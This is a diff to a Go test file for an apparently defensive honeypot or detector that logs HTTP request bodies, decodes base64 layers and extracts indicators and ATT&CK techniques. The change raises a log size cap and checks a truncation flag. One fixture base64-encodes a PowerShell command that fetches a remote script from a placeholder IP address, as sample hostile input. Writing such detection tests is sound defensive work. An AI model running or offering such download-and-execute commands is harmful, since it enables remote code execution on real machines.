@@ -257,18 +257,19 @@ func TestNemesIISBodyCap(t *testing.T) {
 	}
 }
 
-// A text body is logged (cut at 2 KiB) and read for indicators, also inside the layers it carries
+// A text body is logged (cut at 16 KiB) and read for indicators, also inside the layers it carries
 // encoded; a Windows command line in it gives its techniques.
 func TestNemesIISBodyEncodedCommand(t *testing.T) {
 	n := newNemTest(t)
 	cmd := "powershell -nop -c iwr http://203.0.113.9/a.ps1"
-	text := base64.StdEncoding.EncodeToString([]byte(cmd)) + "\n" + strings.Repeat("# padding line\n", 300)
+	text := base64.StdEncoding.EncodeToString([]byte(cmd)) + "\n" + strings.Repeat("# padding line\n", 1300)
 	if rec := n.send("POST", "text-body", []byte(text), false, []string{`Response.Write("ok")`}, "Content-Type", "text/plain"); rec.Code != 200 || rec.Body.String() != "ok" {
 		t.Fatalf("%d %q", rec.Code, rec.Body.String())
 	}
 	ev := n.last("nemesiis", "text-body")
-	if b, _ := ev["body"].(string); len(b) > unmatchedLog || len(b) < unmatchedLog-3 || !strings.HasPrefix(b, base64.StdEncoding.EncodeToString([]byte(cmd))+"\uFFFD# padding") {
-		t.Errorf("body %d bytes: %q", len(b), b)
+	if b, _ := ev["body"].(string); len(b) > nemesiisLog || len(b) < nemesiisLog-3 || !strings.HasPrefix(b, base64.StdEncoding.EncodeToString([]byte(cmd))+"\uFFFD# padding") ||
+		ev["logged_truncated"] != true {
+		t.Errorf("body %d bytes, logged_truncated %v: %.80q", len(b), ev["logged_truncated"], b)
 	}
 	if _, ok := ev["body_kind"]; ok {
 		t.Errorf("text has a body_kind: %v", ev)
@@ -284,7 +285,7 @@ func TestNemesIISBodyEncodedCommand(t *testing.T) {
 	}
 	// text that is no command line gives its indicators but no technique
 	n.send("POST", "text-plain", []byte("see http://203.0.113.10/x for details"), false, []string{`Response.Write("ok")`})
-	if ev := n.last("nemesiis", "text-plain"); nemHas(ev["attack"], "T1105") || !n.ioc("url", "http://203.0.113.10/") {
+	if ev := n.last("nemesiis", "text-plain"); nemHas(ev["attack"], "T1105") || !n.ioc("url", "http://203.0.113.10/") || ev["logged_truncated"] != false {
 		t.Errorf("plain text: %v", ev)
 	}
 	// a probe's body (no breakout) gives its indicators too
